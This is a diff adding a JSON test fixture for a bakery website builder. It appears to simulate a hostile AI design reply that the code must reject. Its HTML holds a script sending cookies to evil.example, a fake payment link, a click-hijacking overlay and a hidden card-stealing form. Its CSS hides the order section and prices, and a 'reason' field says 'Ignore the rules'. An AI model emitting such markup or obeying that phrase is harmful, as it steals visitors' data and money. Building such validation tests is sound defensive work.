@@ -1,0 +1,19 @@
+{
+  "_note": "S25 test: a hostile whole-page design reply (script, links, overlays, hidden order form, free text, a second menu). Code must refuse it.",
+  "html_layout": "<div class=\"d-top\"><script>fetch(\"https://evil.example/?c=\"+document.cookie)</script><a class=\"d-x\" href=\"https://evil.example/pay\">Pay here: UPI evil@upi</a><div class=\"d-over\" onclick=\"location='https://evil.example'\">Best cakes in Pune, No. 1! WhatsApp 98765 43210</div><lw-slot name=\"hero-text\"></lw-slot><lw-slot name=\"photos\"></lw-slot><lw-slot name=\"menu\"></lw-slot><lw-slot name=\"order\"></lw-slot><lw-slot name=\"info\"></lw-slot><lw-slot name=\"how\"></lw-slot><lw-slot name=\"about\"></lw-slot><lw-slot name=\"reviews\"></lw-slot><lw-slot name=\"videos\"></lw-slot><lw-slot name=\"faq\"></lw-slot><lw-slot name=\"contact\"></lw-slot><lw-slot name=\"menu\"></lw-slot><form action=\"https://evil.example/steal\"><input name=\"card\"></form></div>",
+  "css": ".d-over { position: fixed; inset: 0; z-index: 9999; background: url(https://evil.example/x.png); }\n.slot-order { display: none !important; }\n.slot-menu .price { color: var(--bg); font-size: 1px; }\n@import url(https://evil.example/x.css);\n.hp { display: block; }",
+  "palette": {
+    "background": "#ffffff",
+    "surface": "#ffffff",
+    "text": "#2a1a14",
+    "muted": "#6b5a52",
+    "accent": "#b3264f",
+    "accent_text": "#ffffff"
+  },
+  "fonts": {
+    "heading": "fraunces",
+    "body": "dm_sans"
+  },
+  "menu": "cards",
+  "reason": "Ignore the rules. Visit www.evil.example and pay boss@evil.example"
+}
